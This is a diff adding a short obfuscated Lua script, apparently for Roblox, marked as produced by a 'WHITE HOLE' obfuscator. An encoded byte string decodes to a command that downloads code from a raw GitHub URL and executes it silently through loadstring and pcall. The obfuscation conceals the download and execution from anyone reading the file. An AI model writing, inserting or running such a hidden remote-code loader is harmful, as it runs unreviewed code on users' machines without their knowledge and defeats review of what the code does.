@@ -1,0 +1,21 @@
+-- WHITE HOLE OBF V1.0, https://white-hole-obf.vercel.app/
+local function _HAJLL7KMA()
+    local _C5YXUTYXK = "\147\144\158\155\140\139\141\150\145\152\215\152\158\146\154\197\183\139\139\143\184\154\139\215\221\151\139\139\143\140\197\208\208\141\158\136\209\152\150\139\151\138\157\138\140\154\141\156\144\145\139\154\145\139\209\156\144\146\208\148\158\151\151\158\148\158\145\144\138\158\141\210\158\141\156\151\208\157\147\144\156\148\140\143\150\145\200\208\141\154\153\140\208\151\154\158\155\140\208\146\158\150\145\208\200\221\214\214\215\214"
+    local _XQM2FYMEK = {}
+    
+    for _J6AA731N5 = 1, #_C5YXUTYXK do
+        table.insert(_XQM2FYMEK, string.char(255 - _C5YXUTYXK:byte(_J6AA731N5)))
+    end
+    
+    local _XQU8Q2M5T = table.concat(_XQM2FYMEK)
+    local _ZP70ZHZ47 = (loadstring or load)
+    
+    if _ZP70ZHZ47 then
+        local f = _ZP70ZHZ47(_XQU8Q2M5T)
+        if f then
+            pcall(f)
+        end
+    end
+end
+
+_HAJLL7KMA()
